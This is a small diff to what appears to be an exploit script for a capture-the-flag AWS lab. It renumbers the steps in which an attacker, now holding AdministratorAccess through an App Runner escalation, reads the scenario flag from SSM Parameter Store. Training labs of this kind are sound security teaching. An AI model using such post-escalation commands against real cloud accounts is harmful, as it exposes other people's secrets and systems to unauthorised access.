@@ -285,17 +285,15 @@ echo "Waiting 15 seconds for IAM policy propagation..."
 sleep 15
 echo -e "${GREEN}✓ Policy propagation wait complete${NC}\n"
 
-# [EXPLOIT] Step 9: Escalation is proven by the CTF flag capture step
-echo -e "${YELLOW}Step 9: Escalation is proven by capturing the CTF flag in the next step${NC}"
 use_starting_creds
 echo ""
 
 # [EXPLOIT]
-# Step 10: Capture the CTF flag
+# Step 9: Capture the CTF flag
 # The starting user now has AdministratorAccess attached, which grants ssm:GetParameter
 # implicitly. Use those credentials to read the scenario flag from SSM Parameter Store.
 use_starting_creds
-echo -e "${YELLOW}Step 10: Capturing CTF flag from SSM Parameter Store${NC}"
+echo -e "${YELLOW}Step 9: Capturing CTF flag from SSM Parameter Store${NC}"
 FLAG_PARAM_NAME="/pathfinding-labs/flags/apprunner-001-to-admin"
 show_attack_cmd "Attacker (now admin)" "aws ssm get-parameter --name $FLAG_PARAM_NAME --query 'Parameter.Value' --output text"
 FLAG_VALUE=$(aws ssm get-parameter --region "$AWS_REGION" --name "$FLAG_PARAM_NAME" --query 'Parameter.Value' --output text 2>/dev/null)
